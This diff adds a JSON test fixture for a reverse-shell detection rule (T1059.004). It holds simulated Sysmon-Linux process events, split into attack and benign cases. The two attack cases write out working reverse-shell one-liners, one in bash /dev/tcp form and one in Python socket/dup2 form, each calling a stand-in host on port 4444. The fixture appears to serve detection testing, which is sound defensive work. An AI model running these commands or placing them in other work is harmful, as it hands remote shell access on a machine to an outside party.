@@ -1,0 +1,105 @@
+{
+  "rule_file": "sig_006_reverse_shell.yml",
+  "rule_id": "8a4e3d90-7c1b-4e6a-9d2f-000000000006",
+  "technique_id": "T1059.004",
+  "attack": [
+    {
+      "case": "bash_dev_tcp_reverse_shell",
+      "offset_seconds": -90,
+      "event": {
+        "ecs": {"version": "8.11"},
+        "event": {
+          "dataset": "sysmon.linux",
+          "kind": "event",
+          "category": "process",
+          "action": "process_started",
+          "code": "1",
+          "original": "<Event><System><EventID>1</EventID></System><EventData><Data Name=\"Image\">/usr/bin/bash</Data><Data Name=\"CommandLine\">bash -c \"bash -i >& /dev/tcp/198.51.100.20/4444 0>&1\"</Data></EventData></Event>"
+        },
+        "observer": {"product": "sysmon-linux"},
+        "host": {"name": "victim-linux"},
+        "user": {"name": "vagrant"},
+        "process": {
+          "pid": 4601,
+          "executable": "/usr/bin/bash",
+          "name": "bash",
+          "command_line": "bash -c \"bash -i >& /dev/tcp/198.51.100.20/4444 0>&1\""
+        }
+      }
+    },
+    {
+      "case": "python_socket_dup2_reverse_shell",
+      "offset_seconds": -85,
+      "event": {
+        "ecs": {"version": "8.11"},
+        "event": {
+          "dataset": "sysmon.linux",
+          "kind": "event",
+          "category": "process",
+          "action": "process_started",
+          "code": "1",
+          "original": "<Event><System><EventID>1</EventID></System><EventData><Data Name=\"Image\">/usr/bin/python3.12</Data><Data Name=\"CommandLine\">python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"198.51.100.20\",4444));os.dup2(s.fileno(),0);subprocess.call([\"/bin/sh\",\"-i\"])'</Data></EventData></Event>"
+        },
+        "observer": {"product": "sysmon-linux"},
+        "host": {"name": "victim-linux"},
+        "user": {"name": "vagrant"},
+        "process": {
+          "pid": 4602,
+          "executable": "/usr/bin/python3.12",
+          "name": "python3.12",
+          "command_line": "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"198.51.100.20\",4444));os.dup2(s.fileno(),0);subprocess.call([\"/bin/sh\",\"-i\"])'"
+        }
+      }
+    }
+  ],
+  "benign": [
+    {
+      "case": "nc_port_probe_no_exec",
+      "offset_seconds": -75,
+      "event": {
+        "ecs": {"version": "8.11"},
+        "event": {
+          "dataset": "sysmon.linux",
+          "kind": "event",
+          "category": "process",
+          "action": "process_started",
+          "code": "1",
+          "original": "<Event><System><EventID>1</EventID></System><EventData><Data Name=\"Image\">/usr/bin/nc</Data><Data Name=\"CommandLine\">nc -zv 192.168.100.10 5080</Data></EventData></Event>"
+        },
+        "observer": {"product": "sysmon-linux"},
+        "host": {"name": "victim-linux"},
+        "user": {"name": "vagrant"},
+        "process": {
+          "pid": 4610,
+          "executable": "/usr/bin/nc",
+          "name": "nc",
+          "command_line": "nc -zv 192.168.100.10 5080"
+        }
+      }
+    },
+    {
+      "case": "python_socket_hostname_check",
+      "offset_seconds": -70,
+      "event": {
+        "ecs": {"version": "8.11"},
+        "event": {
+          "dataset": "sysmon.linux",
+          "kind": "event",
+          "category": "process",
+          "action": "process_started",
+          "code": "1",
+          "original": "<Event><System><EventID>1</EventID></System><EventData><Data Name=\"Image\">/usr/bin/python3.12</Data><Data Name=\"CommandLine\">python3 -c 'import socket; print(socket.gethostname())'</Data></EventData></Event>"
+        },
+        "observer": {"product": "sysmon-linux"},
+        "host": {"name": "victim-linux"},
+        "user": {"name": "vagrant"},
+        "process": {
+          "pid": 4611,
+          "executable": "/usr/bin/python3.12",
+          "name": "python3.12",
+          "command_line": "python3 -c 'import socket; print(socket.gethostname())'"
+        }
+      }
+    }
+  ]
+}
